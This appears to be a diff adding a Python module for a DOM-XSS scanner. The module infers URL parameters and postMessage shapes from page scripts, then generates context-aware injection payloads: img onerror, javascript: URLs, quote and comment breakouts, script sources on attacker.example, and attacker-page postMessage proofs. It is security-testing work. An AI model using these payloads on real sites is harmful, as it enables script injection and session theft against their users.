@@ -1,0 +1,266 @@
+"""What to put into a page's address, its window name or a message, and how to get from
+where it arrives to running script. Pure functions; nothing is sent.
+
+Every probe carries one random word, `mark`. While looking, each input holds the mark with
+a number; while proving, the word is the name of a function only the test browser has.
+"""
+
+from __future__ import annotations
+
+import json
+import re
+from dataclasses import dataclass
+from typing import Any, Iterable, Mapping, Sequence
+from urllib.parse import parse_qsl, quote, urljoin, urlsplit, urlunsplit
+
+MAX_NAMES = 25  # parameters guessed from the scripts
+MAX_MESSAGES = 24
+_LEFT_AS_IS = ":/()!*,;@$~-._"  # code that does not decode still gets them
+
+_NAMES = (
+    re.compile(r"""(?i)\b(?:get|has|getAll|\w*param\w*|\w*query\w*)\(\s*["']([\w.\-\[\]]{1,40})["']"""),
+    re.compile(r"[?&#]([A-Za-z_][\w\-]{0,39})="),
+    re.compile(r"(?i)\b(?:params|query|qs|args|search|hash)\.([A-Za-z_]\w{0,39})\b"),
+)
+_READS_ADDRESS = re.compile(r"\blocation\b|URLSearchParams|document\.URL")
+_NOT_NAMES = frozenset((
+    "get", "has", "set", "append", "delete", "split", "replace", "slice", "substr", "substring", "indexOf", "length", "toString", "match", "forEach",
+    "keys", "entries", "push", "join", "map", "test", "search", "startsWith", "includes", "charAt", "trim", "getAll", "content-type", "Content-Type"))
+_LISTENS = re.compile(r"""["']message["']\s*,\s*(?:\w+\.)*(\w+)?|\bonmessage\s*=\s*(\w+)?""")
+_PROPERTY = re.compile(r"(?<=[\w$)\]?])\.([A-Za-z_]\w{0,39})\b(?!\s*\()")
+_CHAIN = re.compile(r"\bdata\??\.([A-Za-z_]\w{0,39})\??\.([A-Za-z_]\w{0,39})\b(?!\s*\()")
+_TAKEN_APART = re.compile(r"\{([\w\s,:]{1,300})\}\s*=\s*")
+_EQUALS = re.compile(r"""\.([A-Za-z_]\w{0,39})\s*[!=]==?\s*["']([^"'\\]{1,60})["']|["']([^"'\\]{1,60})["']\s*[!=]==?\s*(?:\w+\.)*?\w+\.([A-Za-z_]\w{0,39})\b""")
+_SWITCH = re.compile(r"\bswitch\s*\([^(){}]*?\.?([A-Za-z_]\w{0,39})\s*\)")
+_CASE = re.compile(r"""\bcase\s*["']([^"'\\]{1,60})["']""")
+_NOT_DATA = _NOT_NAMES | frozenset((
+    "data", "origin", "source", "ports", "innerHTML", "outerHTML", "textContent", "innerText", "body", "href", "style", "location", "document", "window",
+    "parentNode", "firstChild", "className", "prototype", "currentTarget", "preventDefault", "log", "parse", "stringify"))
+
+
+@dataclass(frozen=True, eq=False)
+class Input:
+    """One thing an attacker sets. shape: the message, where None stands for the value;
+    as_text: it is sent as JSON text; base: what the captured address had there."""
+
+    source: str  # "query", "hash", "window.name", "referrer" or "message"
+    name: str = ""
+    base: str = ""
+    shape: Any = None
+    as_text: bool = False
+
+    @property
+    def told(self) -> str:
+        return {"query": f"the parameter {self.name}", "hash": f"{self.name} in the fragment" if self.name else "the fragment (#)",
+                "message": "a postMessage" + (f" ({self.name})" if self.name else "")}.get(self.source, self.source)
+
+
+def parameter_names(scripts: Sequence[str]) -> list[str]:
+    """Names that the scripts of a page read from its address, likely ones first."""
+    near: dict[str, None] = {}
+    far: dict[str, None] = {}
+    for text in sorted(scripts, key=len)[:40]:
+        places = [m.start() for m in _READS_ADDRESS.finditer(text[:2_000_000])][:200]
+        if not places:
+            continue
+        for pattern in _NAMES:
+            for match in pattern.finditer(text[:2_000_000]):
+                name = match.group(1)
+                if name in _NOT_NAMES:
+                    continue
+                (near if any(-200 < match.start() - at < 1500 for at in places) else far).setdefault(name)
+    return list(dict.fromkeys([*near, *far]))[:MAX_NAMES]
+
+
+def message_inputs(scripts: Sequence[str]) -> list[Input]:
+    """Messages in the shapes that the handlers seem to expect, one Input for each place in them."""
+    shapes: dict[str, Any] = {}
+    listens = False
+    for text in scripts:
+        for match in list(_LISTENS.finditer(text))[:10]:
+            listens = True
+            code = text[match.start():match.start() + 2500]
+            name = match.group(1) or match.group(2)
+            if name and name != "function" and (there := re.search(rf"\bfunction\s+{name}\b|\b{name}\s*[=:]\s*(?:async\s*)?(?:function|\()", text)):
+                code = text[there.start():there.start() + 2500]
+            names = dict.fromkeys(n for n in _PROPERTY.findall(code) if n not in _NOT_DATA)
+            for taken in _TAKEN_APART.findall(code):
+                names.update(dict.fromkeys(n for n in re.findall(r"(?:^|,)\s*(\w+)", taken) if n not in _NOT_DATA))
+            chains: dict[str, dict[str, None]] = {}
+            for outer, inner in _CHAIN.findall(code):
+                if inner not in _NOT_NAMES:
+                    chains.setdefault(outer, {})[inner] = None
+            asked: dict[str, list[str]] = {}
+            for a, b, c, d in _EQUALS.findall(code):
+                asked.setdefault(a or d, []).append(b or c)
+            for switch in _SWITCH.finditer(code):
+                asked.setdefault(switch.group(1), []).extend(_CASE.findall(code[switch.end():]))
+            whole = {**dict.fromkeys(list(names)[:12]), **{k: dict.fromkeys(v) for k, v in chains.items()}}
+            whole = {k: v for k, v in whole.items() if k != "type" or asked.get("type")}
+            for key, values in asked.items():
+                if key in ("origin", "data", "source"):
+                    continue
+                for value in dict.fromkeys(values[:10]):
+                    others = {k: v[0] for k, v in asked.items() if k not in (key, "origin", "data", "source") and v}
+                    shape = {**whole, **others, key: value}
+                    shapes.setdefault(json.dumps(shape), shape)
+            if whole and not shapes:
+                shapes.setdefault(json.dumps(whole), whole)
+    if not listens:
+        return []
+    out = [Input("message", "the message itself")]
+    messages = 1
+    for shape in shapes.values():
+        for as_text in (False, True):
+            if messages < MAX_MESSAGES:
+                messages += 1
+                out += [Input("message", path, shape=shape, as_text=as_text) for path in _places(shape)]
+    return out
+
+
+def _places(shape: Mapping[str, Any], before: str = "") -> list[str]:
+    out = []
+    for key, value in shape.items():
+        if value is None:
+            out.append(before + key)
+        elif isinstance(value, Mapping):
+            out += _places(value, f"{before}{key}.")
+    return out
+
+
+def message(shape: Any, as_text: bool, values: Mapping[str, str]) -> Any:
+    """The message with a value at each of its places; places without one get "x"."""
+    if shape is None:
+        return next(iter(values.values()), "x")
+
+    def fill(part: Mapping[str, Any], before: str) -> dict[str, Any]:
+        return {k: values.get(before + k, "x") if v is None else fill(v, f"{before}{k}.") if isinstance(v, Mapping) else v for k, v in part.items()}
+
+    filled = fill(shape, "")
+    return json.dumps(filled) if as_text else filled
+
+
+def address(url: str, values: Mapping[Input, str]) -> str:
+    """The address with values for its parameters and fragment; the rest stays."""
+    parts = urlsplit(url)
+    wanted = {i.name: v for i, v in values.items() if i.source == "query"}
+    pairs = []
+    for name, value in parse_qsl(parts.query, keep_blank_values=True):
+        pairs.append(f"{quote(name, safe='')}={quote(wanted.pop(name, value), safe=_LEFT_AS_IS)}")
+    pairs += [f"{quote(name, safe='')}={quote(value, safe=_LEFT_AS_IS)}" for name, value in wanted.items()]
+    query = "&".join(pairs) if any(i.source == "query" for i in values) else parts.query
+    fragment = "&".join([*(v.replace("%", "%25") for i, v in values.items() if i.source == "hash" and not i.name),
+                         *(f"{quote(i.name, safe='')}={quote(v, safe=_LEFT_AS_IS)}" for i, v in values.items() if i.source == "hash" and i.name)])
+    return urlunsplit(parts._replace(query=query, fragment=fragment))
+
+
+# --- from where it arrives to running script ----------------------------------------------------
+
+_RAW_TEXT = re.compile(r"(?i)<(/?)(script|style|textarea|title|noscript|xmp|iframe|noembed|noframes)\b[^>]*>")
+
+
+def markup_place(before: str) -> str:
+    """What ends the place in markup that this text leaves off at."""
+    opened = ""
+    for match in _RAW_TEXT.finditer(before):
+        name = match.group(2).lower()
+        if not opened and not match.group(1):
+            opened = name
+        elif match.group(1) and name == opened:
+            opened = ""
+    if opened:
+        return f"</{opened}>"
+    if before.rfind("<!--") > before.rfind("-->"):
+        return "-->"
+    at, inside, quoted = 0, False, ""
+    while at < len(before):
+        char = before[at]
+        if quoted:
+            if char == quoted:
+                quoted = ""
+        elif inside:
+            if char in "\"'" and before[:at].rstrip().endswith("="):
+                quoted = char
+            elif char == ">":
+                inside = False
+        elif char == "<" and re.match(r"</?[A-Za-z]", before[at:at + 3]):
+            inside = True
+        at += 1
+    return f"{quoted}>" if inside else ""
+
+
+def _address_attribute(before: str) -> bool:
+    return re.search(r"""(?i)\s(?:href|src|action|formaction|data)\s*=\s*["']?$""", before[-60:]) is not None
+
+
+def code_place(before: str) -> str:
+    """The quote or comment this code leaves off in: a quote, "`", "//", "/*" or nothing."""
+    at, inside = 0, ""
+    while at < len(before):
+        two = before[at:at + 2]
+        if inside in ("'", '"', "`"):
+            if before[at] == "\\":
+                at += 2
+                continue
+            if before[at] == inside:
+                inside = ""
+        elif inside == "//":
+            if before[at] == "\n":
+                inside = ""
+        elif inside == "/*":
+            if two == "*/":
+                inside = ""
+                at += 1
+        elif two in ("//", "/*"):
+            inside = two
+            at += 1
+        elif before[at] in "'\"`":
+            inside = before[at]
+        at += 1
+    return inside
+
+
+def proofs(kind: str, before: str, mark: str) -> list[str]:
+    """Values to try, best first. kind: markup, code, script (the address of one) or address."""
+    run = f"{mark}(origin)"
+    if kind == "markup":
+        image = f"<img/src/onerror={run}>"
+        out = [markup_place(before) + image]
+        if _address_attribute(before):
+            out.append(f"javascript:{run}")
+        return list(dict.fromkeys([*out, f"\"'></title></textarea></style></script></noscript>-->{image}"]))
+    if kind == "code":
+        place = code_place(before)
+        if place == "`":
+            return ["${" + run + "}", f"`-{run}-`"]
+        if place in ("'", '"'):
+            return [f"{place}-{run}-{place}", f"{place};{run}//", f"{place});{run}//", f"\\{place}-{run}//"]
+        if place:
+            return [f"\n{run}//" if place == "//" else f"*/{run}//"]
+        return [run, f"0;{run}//", f"0);{run}//"]
+    if kind == "script":
+        return [f"//{mark}.invalid/x.js", f"https://{mark}.invalid/x.js", f"data:text/javascript,{run}//"]
+    return [f"javascript:{run}", f"https://{mark}.invalid/", f"//{mark}.invalid/"]
+
+
+def starts_there(value: str, before: str, base: str, page: str) -> bool:
+    """Whether what the attacker gives is the start of an address."""
+    if base and before.endswith(base):
+        before = before[:-len(base)]
+    return before in ("", urljoin(page, ".")) or (bool(before) and before == urljoin(page, "/") and value.startswith("/"))
+
+
+def shown_proof(item: Input, page: str, value: str, mark: str) -> str:
+    """How a person repeats it, with alert() for the function only the test browser has."""
+    value = value.replace(f"{mark}(origin)", "alert(origin)").replace(f"{mark}.invalid", "attacker.example")
+    if item.source in ("query", "hash"):
+        return address(page, {item: value})
+    target = json.dumps(page)
+    if item.source == "window.name":
+        script = f"open({target}, {json.dumps(value)})"
+    elif item.source == "referrer":
+        return f"A link to {page} with referrerpolicy=unsafe-url, on a page whose address ends with ?{value}"
+    else:
+        sent = message(item.shape, item.as_text, {item.name: value})
+        script = f"w = open({target}); setTimeout(() => w.postMessage({json.dumps(sent, ensure_ascii=False)}, '*'), 3000)"
+    return "On a page of the attacker, after a click: " + script
